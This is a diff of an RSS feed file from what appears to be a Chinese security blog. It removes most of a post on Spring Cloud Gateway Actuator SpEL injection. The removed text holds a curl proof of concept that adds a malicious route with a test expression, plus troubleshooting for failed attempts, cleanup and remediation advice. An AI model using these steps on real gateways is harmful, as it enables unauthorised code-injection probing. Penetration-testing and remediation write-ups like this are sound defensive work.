@@ -22,39 +22,4 @@
 &lt;/tr&gt;
 &lt;/tbody&gt;
 &lt;/table&gt;
-&lt;p&gt;&lt;strong&gt;第二条是最容易被忽略的&lt;/strong&gt;：很多环境版本对，但 Actuator 没开，打不了，别以为是 payload 写错了。&lt;/p&gt;
-&lt;h2 id="最小验证只用无害表达式"&gt;最小验证（只用无害表达式）
-&lt;/h2&gt;&lt;figure class="codeblock" data-lang="Shell"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-bash" data-lang="bash"&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt; 1&lt;/span&gt;&lt;span class="cl"&gt;&lt;span class="c1"&gt;# 1. 看路由列表能不能读&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt; 2&lt;/span&gt;&lt;span class="cl"&gt;curl -s https://target/actuator/gateway/routes
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt; 3&lt;/span&gt;&lt;span class="cl"&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt; 4&lt;/span&gt;&lt;span class="cl"&gt;&lt;span class="c1"&gt;# 2. 添加一条带 SpEL 的路由（表达式只算一个常量，不执行命令）&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt; 5&lt;/span&gt;&lt;span class="cl"&gt;curl -s -X POST https://target/actuator/gateway/routes/hacktest &lt;span class="se"&gt;\
-&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt; 6&lt;/span&gt;&lt;span class="cl"&gt; -H &lt;span class="s2"&gt;&amp;#34;Content-Type: application/json&amp;#34;&lt;/span&gt; &lt;span class="se"&gt;\
-&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt; 7&lt;/span&gt;&lt;span class="cl"&gt; -d &lt;span class="s1"&gt;&amp;#39;{&amp;#34;predicate&amp;#34;:&amp;#34;Paths=/**&amp;#34;,&amp;#34;filters&amp;#34;:[{&amp;#34;name&amp;#34;:&amp;#34;AddResponseHeader&amp;#34;,&amp;#34;args&amp;#34;:{&amp;#34;name&amp;#34;:&amp;#34;X-Test&amp;#34;,&amp;#34;values&amp;#34;:[&amp;#34;#{2*3}&amp;#34;]}}],&amp;#34;uri&amp;#34;:&amp;#34;http://example.org&amp;#34;}&amp;#39;&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt; 8&lt;/span&gt;&lt;span class="cl"&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt; 9&lt;/span&gt;&lt;span class="cl"&gt;&lt;span class="c1"&gt;# 3. 刷新让路由生效&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt;10&lt;/span&gt;&lt;span class="cl"&gt;curl -s -X POST https://target/actuator/gateway/refresh
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt;11&lt;/span&gt;&lt;span class="cl"&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt;12&lt;/span&gt;&lt;span class="cl"&gt;&lt;span class="c1"&gt;# 4. 访问刚才的路由，看响应头里是不是 6&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt;13&lt;/span&gt;&lt;span class="cl"&gt;curl -sI https://target/hacktest&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
-&lt;p&gt;响应头 &lt;code&gt;X-Test: 6&lt;/code&gt; 出现，就证明 SpEL 被求值了 —— 这一步已经是&amp;quot;能执行表达式&amp;quot;的铁证，不需要再往下打命令。&lt;/p&gt;
-&lt;p&gt;&lt;strong&gt;验证完把路由删掉&lt;/strong&gt;：&lt;code&gt;DELETE /actuator/gateway/routes/hacktest&lt;/code&gt; 再 &lt;code&gt;refresh&lt;/code&gt;，别给客户留垃圾配置。&lt;/p&gt;
-&lt;h2 id="打不通怎么查"&gt;打不通怎么查
-&lt;/h2&gt;&lt;ol&gt;
-&lt;li&gt;&lt;strong&gt;&lt;code&gt;/actuator/gateway/routes&lt;/code&gt; 回 404&lt;/strong&gt;：Actuator 端点没开，或路径被改，这条路结束。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;回 401/403&lt;/strong&gt;：Actuator 有鉴权，需要先拿凭据。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;POST 返回 201 但访问路由 404&lt;/strong&gt;：忘记 &lt;code&gt;refresh&lt;/code&gt;，或必须带 &lt;code&gt;spring.cloud.gateway.actuator.verbose.enabled=true&lt;/code&gt; 才会暴露路由操作。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;表达式没求值&lt;/strong&gt;：payload 里 &lt;code&gt;#{}&lt;/code&gt; 被 JSON 转义坏了，检查引号层级。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;回 500 带 SpEL 报错&lt;/strong&gt;：表达式语法对，但被沙箱/过滤器限制，换简单表达式先确认通道。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;版本高于边界&lt;/strong&gt;：3.0.7 / 3.1.1 已修，别硬打。&lt;/li&gt;
-&lt;/ol&gt;
-&lt;h2 id="修复"&gt;修复
-&lt;/h2&gt;&lt;ul&gt;
-&lt;li&gt;升级到 &lt;strong&gt;3.1.1+ 或 3.0.7+&lt;/strong&gt;&lt;/li&gt;
-&lt;li&gt;不需要 Actuator 就 &lt;code&gt;management.endpoints.web.exposure.include=health&lt;/code&gt;，只留健康检查&lt;/li&gt;
-&lt;li&gt;Actuator 一律不暴露公网，加认证&lt;/li&gt;
-&lt;li&gt;网关层对 &lt;code&gt;/actuator/**&lt;/code&gt; 直接 403&lt;/li&gt;
-&lt;/ul&gt;
-&lt;h2 id="一条经验"&gt;一条经验
-&lt;/h2&gt;&lt;p&gt;这个漏洞的利用门槛低（一条 JSON 就能打），但&lt;strong&gt;触发面窄&lt;/strong&gt;（要求 Actuator 开）。所以资产梳理时，&amp;ldquo;Spring Cloud Gateway + Actuator 暴露&amp;quot;这两个特征同时出现，才值得优先看。&lt;/p&gt;
-&lt;p&gt;延伸阅读：&lt;a class="link" href="https://www.souljian.cn/p/spring-family-overview/" &gt;Spring家族漏洞速览&lt;/a&gt; · &lt;a class="link" href="https://www.souljian.cn/p/751088170/" &gt;Spring4Shell-CVE-202&lt;/a&gt; · &lt;a class="link" href="https://www.souljian.cn/p/751088159/" &gt;Spring Boot Actuator&lt;/a&gt;&lt;/p&gt;</description></item></channel></rss>
+&lt;p&gt;&lt;strong&gt;第二条是最容易被忽略的&lt;/strong&gt;：很多环境版本对，但 Actuator 没开，打不了，别以为是 payload 写错了。&lt;/p&gt;</description></item></channel></rss>
